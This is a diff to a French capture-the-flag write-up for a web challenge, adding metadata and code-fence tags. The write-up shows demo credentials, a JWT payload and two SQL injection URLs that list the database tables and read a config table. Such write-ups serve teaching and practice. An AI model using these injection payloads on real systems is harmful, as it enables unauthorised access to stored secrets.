@@ -1,6 +1,8 @@
 # Bibliothèque des Rives, writeup
 
-Web - 200 points
+**Catégorie :** Web
+**Points :** 200
+**Auteur :** Loufa
 
 ## Résumé
 
@@ -10,7 +12,7 @@ La recherche du catalogue est vulnérable à une injection SQL. Elle permet de l
 
 La page "Mon espace" donne un accès de démonstration (`000123` / `bienvenue`). Après connexion, le cookie `lecteur_token` est un JWT :
 
-```
+```json
 {"sub": "000123", "name": "Lecteur invité", "role": "lecteur", "exp": ...}
 ```
 
@@ -20,7 +22,7 @@ La page `/gestion` répond 403. Seul le rôle `admin` peut l'ouvrir.
 
 1. Injection SQL. Une apostrophe dans la recherche donne une erreur générique. La requête met la recherche entre parenthèses et sélectionne 8 colonnes. On liste les tables, puis on lit la table `config` :
 
-```
+```text
 /catalogue?q=zzz') UNION SELECT 1,name,2,3,4,5,6,7 FROM sqlite_master WHERE type='table'--
 /catalogue?q=zzz') UNION SELECT 1,cle,valeur,3,4,5,6,7 FROM config--
 ```
